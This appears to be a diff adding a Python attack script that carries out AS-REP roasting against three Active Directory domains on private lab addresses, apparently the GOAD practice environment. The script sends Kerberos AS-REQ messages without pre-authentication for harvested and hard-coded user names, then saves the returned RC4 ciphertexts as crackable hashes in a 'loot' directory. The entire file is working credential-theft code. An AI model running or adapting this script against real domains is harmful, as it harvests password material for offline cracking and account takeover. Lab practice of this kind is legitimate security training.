@@ -1,0 +1,114 @@
+#!/usr/bin/env python3
+"""AS-REP Roasting via impacket.krb5 low-level (no scripts)."""
+import os, sys, struct, datetime
+from impacket.krb5 import constants
+from impacket.krb5.types import Principal, KerberosTime
+from impacket.krb5.asn1 import AS_REQ, AS_REP, KRB_ERROR, KDCOptions, seq_set
+from pyasn1.codec.der import encoder, decoder
+import socket
+
+REALMS = [
+    ('SEVENKINGDOMS.LOCAL', '192.168.56.10', 'sevenkingdoms'),
+    ('NORTH.SEVENKINGDOMS.LOCAL', '192.168.56.11', 'north'),
+    ('ESSOS.LOCAL', '192.168.56.12', 'essos'),
+]
+
+def kdc_xact(dc_ip, data, port=88, timeout=8):
+    s = socket.socket()
+    s.settimeout(timeout)
+    s.connect((dc_ip, port))
+    s.sendall(struct.pack('>I', len(data)) + data)
+    hdr = b''
+    while len(hdr) < 4:
+        chunk = s.recv(4 - len(hdr))
+        if not chunk: break
+        hdr += chunk
+    if len(hdr) < 4:
+        s.close()
+        return None
+    ln = struct.unpack('>I', hdr)[0]
+    buf = b''
+    while len(buf) < ln:
+        chunk = s.recv(ln - len(buf))
+        if not chunk: break
+        buf += chunk
+    s.close()
+    return buf
+
+def asreq_build(user, realm):
+    asreq = AS_REQ()
+    asreq['pvno'] = 5
+    asreq['msg-type'] = 10  # AS-REQ
+    body = asreq['req-body']
+    kdcopt = KDCOptions()
+    kdcopt['forwardable'] = 1
+    kdcopt['renewable'] = 1
+    kdcopt['renewable-ok'] = 1
+    body['kdc-options'] = kdcopt
+    body['cname'] = Principal(user, type=constants.PrincipalNameType.NT_PRINCIPAL.value)
+    body['realm'] = realm
+    body['sname'] = Principal('krbtgt', realm, type=constants.PrincipalNameType.NT_SRV_INST.value)
+    body['till'] = KerberosTime.asn1(datetime.datetime.utcnow() + datetime.timedelta(days=1))
+    body['rtime'] = KerberosTime.asn1(datetime.datetime.utcnow() + datetime.timedelta(days=1))
+    body['nonce'] = struct.unpack('Q', os.urandom(8))[0]
+    seq_set(body, 'etype', [23, 17, 18])
+    return encoder.encode(asreq)
+
+def try_parse_asrep(blob):
+    try:
+        asrep, _ = decoder.decode(blob, asn1Spec=AS_REP())
+        cname = str(asrep['cname'])
+        crealm = str(asrep['crealm'])
+        etype = int(asrep['enc-part']['etype'])
+        cipher = bytes(asrep['enc-part']['cipher'])
+        return ('ASREP', cname, crealm, etype, cipher)
+    except Exception:
+        return None
+
+def try_parse_krberr(blob):
+    try:
+        err, _ = decoder.decode(blob, asn1Spec=KRB_ERROR())
+        ecode = int(err['error-code'])
+        etext = str(err['e-text']) if 'e-text' in err else ''
+        return ('KRBERR', ecode, etext)
+    except Exception:
+        return None
+
+# Load user lists + extra GOAD known users
+EXTRA = {
+    'sevenkingdoms': ['tyron.lannister','joffrey.baratheon','stannis.baratheon','petyr.baelish','olenna.tyrell','margaery.tyrell','samwell.tarly','gilly','daenerys.targaryen','vardon.eger','lyanna.mormont'],
+    'north': ['theon.greyjoy','roose.bolton','walder.frey','lysa.arryn','robert.arryn','ramsay.bolton','euron.greyjoy','yara.greyjoy','asha.greyjoy','melisandre','davos.seaworth'],
+    'essos': ['tyrion.lannister','daario.naharis','grey.worm','jorah.mormont','drogon','viserys.targaryen','illyrio.mopatis','barristan.selmy','rhaegal','vardon.eger'],
+}
+
+summary = {}
+for realm, dc, short in REALMS:
+    uf = f'/tmp/loot/users_{short}.txt'
+    users = []
+    if os.path.exists(uf):
+        users = [l.strip() for l in open(uf) if l.strip()]
+    users += EXTRA.get(short, [])
+    users = list(dict.fromkeys(users))  # dedupe, preserve order
+    print(f'\n=== {realm} @ {dc} users={len(users)} ===', flush=True)
+    out_path = f'/tmp/loot/asrep_{short}.txt'
+    out = open(out_path, 'w')
+    hits = 0
+    for u in users:
+        try:
+            blob = asreq_build(u, realm)
+            resp = kdc_xact(dc, blob)
+            if not resp:
+                continue
+            r = try_parse_asrep(resp)
+            if r and r[0] == 'ASREP' and r[3] == 23 and len(r[4]) > 0:
+                out.write(f'$krb5asrep$23${r[1]}@{r[2]}:{r[4].hex()}\n')
+                hits += 1
+        except Exception as e:
+            pass
+    out.close()
+    summary[short] = (len(users), hits, out_path)
+    print(f'  -> {out_path} hits={hits}/{len(users)}', flush=True)
+
+print('\n=== SUMMARY ===', flush=True)
+for k, (n, h, p) in summary.items():
+    print(f'  {k}: {h}/{n} -> {p} ({os.path.getsize(p)} bytes)', flush=True)
